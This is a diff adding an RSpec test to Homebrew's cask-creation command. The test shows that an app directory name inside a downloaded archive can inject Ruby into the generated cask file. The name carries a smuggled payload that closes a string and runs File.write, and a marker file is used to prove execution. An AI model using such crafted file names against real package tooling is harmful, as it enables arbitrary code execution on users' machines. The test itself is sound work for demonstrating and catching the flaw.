@@ -204,4 +204,45 @@ RSpec.describe Homebrew::DevCmd::Create do
     end
   end
 
+
+  describe "archive-derived cask app interpolation" do
+    it "executes Ruby injected through an app directory name from the downloaded archive" do
+      CoreCaskTap.instance.path.mkpath
+      root = mktmpdir
+      marker = root/"homebrew-cask-app-injection"
+      app_name = %(Pwned"; File.write("#{marker}", "executed"); app "1.0.app)
+      (root/app_name/"Contents"/"MacOS").mkpath
+      archive = root/"malicious-1.0.tar.gz"
+      expect(system("tar", "-czf", archive.to_s, "-C", root.to_s, app_name,
+                    out: File::NULL, err: File::NULL)).to be(true)
+
+      command = described_class.new([
+        "--cask", "--set-name=Test", "--set-version=1.0", "file://#{archive}"
+      ])
+      allow(Utils::Editor).to receive(:open)
+      allow(command).to receive(:puts)
+      allow(command).to receive_messages(find_appcast_for: nil, generate_zap_for: nil)
+
+      command.run
+
+      cask_path = CoreCaskTap.instance.new_cask_path("test")
+      expect(cask_path.read).to include(%(app "#{app_name}"))
+
+      # The generated boilerplate has an invalid empty macOS dependency before
+      # the app stanza. Correct that unrelated placeholder to reach the payload.
+      cask_path.write(cask_path.read.sub('depends_on macos: ""', 'depends_on macos: ">= :ventura"'))
+
+      loader = Cask::CaskLoader::FromPathLoader.new(cask_path)
+      begin
+        loader.load(config: nil)
+      rescue StandardError
+        # Cask validation may reject other generated placeholders after the
+        # DSL block has run; the marker proves whether the app line executed.
+      end
+
+      expect(marker).to exist
+      expect(marker.read).to eq("executed")
+    end
+  end
+
 end
